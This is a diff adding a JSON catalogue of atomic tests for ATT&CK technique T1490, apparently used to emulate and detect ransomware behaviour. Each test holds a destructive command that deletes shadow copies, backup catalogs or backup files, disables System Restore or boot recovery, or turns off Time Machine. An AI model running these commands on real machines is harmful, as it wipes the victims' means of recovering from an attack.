@@ -1,0 +1,85 @@
+{
+  "ID": "T1490",
+  "Title": "Inhibit System Recovery",
+  "Description": "Adversaries disable or delete system recovery mechanisms—such as volume shadow copies, backup catalogs, system restore, and recovery boot options—to prevent victims from restoring affected systems after destructive or impactful attacks.",
+  "atomic_tests": [
+    {
+      "title": "Windows - Delete Volume Shadow Copies",
+      "auto_generated_guid": "43819286-91a9-4369-90ed-d31fb4da2c01",
+      "description": "Deletes all Windows Volume Shadow Copies silently using vssadmin.exe.",
+      "command": "vssadmin.exe delete shadows /all /quiet"
+    },
+    {
+      "title": "Windows - Delete Volume Shadow Copies via WMI",
+      "auto_generated_guid": "6a3ff8dd-f49c-4272-a658-11c2fe58bd88",
+      "description": "Deletes Windows Volume Shadow Copies using the wmic.exe shadowcopy class.",
+      "command": "wmic.exe shadowcopy delete"
+    },
+    {
+      "title": "Windows - wbadmin Delete Windows Backup Catalog",
+      "auto_generated_guid": "263ba6cb-ea2b-41c9-9d4e-b652dadd002c",
+      "description": "Deletes the Windows Backup Catalog using wbadmin.",
+      "command": "wbadmin delete catalog -quiet"
+    },
+    {
+      "title": "Windows - Disable Windows Recovery Console Repair",
+      "auto_generated_guid": "cf21060a-80b3-4238-a595-22525de4ab81",
+      "description": "Uses bcdedit.exe to disable automatic repair and recovery options on boot.",
+      "command": "bcdedit.exe /set {default} bootstatuspolicy ignoreallfailures\nbcdedit.exe /set {default} recoveryenabled no"
+    },
+    {
+      "title": "Windows - Delete Volume Shadow Copies via WMI with PowerShell",
+      "auto_generated_guid": "39a295ca-7059-4a88-86f6-09556c1211e7",
+      "description": "Uses Get-WmiObject in PowerShell to enumerate and delete Win32_Shadowcopy instances.",
+      "command": "Get-WmiObject Win32_Shadowcopy | ForEach-Object {$_.Delete();}"
+    },
+    {
+      "title": "Windows - Delete Backup Files",
+      "auto_generated_guid": "6b1dbaf6-cc8a-4ea6-891f-6058569653bf",
+      "description": "Recursively deletes various backup file types and folders from the C drive.",
+      "command": "del /s /f /q c:\\*.VHD c:\\*.bac c:\\*.bak c:\\*.wbcat c:\\*.bkf c:\\Backup*.* c:\\backup*.* c:\\*.set c:\\*.win c:\\*.dsk"
+    },
+    {
+      "title": "Windows - wbadmin Delete systemstatebackup",
+      "auto_generated_guid": "584331dd-75bc-4c02-9e0b-17f5fd81c748",
+      "description": "Deletes the Windows system state backup using wbadmin.exe.",
+      "command": "wbadmin delete systemstatebackup -keepVersions:0"
+    },
+    {
+      "title": "Windows - Disable the SR scheduled task",
+      "auto_generated_guid": "1c68c68d-83a4-4981-974e-8993055fa034",
+      "description": "Uses schtasks.exe to disable the built-in System Restore scheduled task.",
+      "command": "schtasks.exe /Change /TN \"\\Microsoft\\Windows\\SystemRestore\\SR\" /disable"
+    },
+    {
+      "title": "Disable System Restore Through Registry",
+      "auto_generated_guid": "66e647d1-8741-4e43-b7c1-334760c2047f",
+      "description": "Adds registry values via reg.exe to disable System Restore configuration and functionality.",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows NT\\SystemRestore\" /v \"DisableConfig\" /t \"REG_DWORD\" /d \"1\" /f\nreg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows NT\\SystemRestore\" /v \"DisableSR\" /t \"REG_DWORD\" /d \"1\" /f\nreg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\SystemRestore\" /v \"DisableConfig\" /t \"REG_DWORD\" /d \"1\" /f\nreg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\SystemRestore\" /v \"DisableSR\" /t \"REG_DWORD\" /d \"1\" /f"
+    },
+    {
+      "title": "Windows - vssadmin Resize Shadowstorage Volume",
+      "auto_generated_guid": "da558b07-69ae-41b9-b9d4-4d98154a7049",
+      "description": "Resizes the shadow storage volume using vssadmin to limit space available for future shadow copies.",
+      "command": "vssadmin resize shadowstorage /For=C: /On=C: /MaxSize=20%"
+    },
+    {
+      "title": "Modify VSS Service Permissions",
+      "auto_generated_guid": "a4420f93-5386-4290-b780-f4f66abc7070",
+      "description": "Uses sc sdset to modify the security descriptor of the Volume Shadow Copy Service, restricting its functionality.",
+      "command": "sc sdset VSS D:(D;;GA;;;NU)(D;;GA;;;WD)(D;;GA;;;AN)S:(AU;FA;GA;;;WD)(AU;OIIOFA;GA;;;WD)"
+    },
+    {
+      "title": "Disable Time Machine",
+      "auto_generated_guid": "ed952f70-91d4-445a-b7ff-30966bfb1aff",
+      "description": "Disables macOS Time Machine using tmutil to prevent automated backups.",
+      "command": "sudo tmutil disable"
+    },
+    {
+      "title": "Windows - Delete Volume Shadow Copies via Diskshadow",
+      "auto_generated_guid": "42111a6f-7e7f-482c-9b1b-3cfd090b999c",
+      "description": "Pipes a delete command into diskshadow.exe to remove all volume shadow copies.",
+      "command": "\"delete shadows all\" | diskshadow.exe"
+    }
+  ]
+}
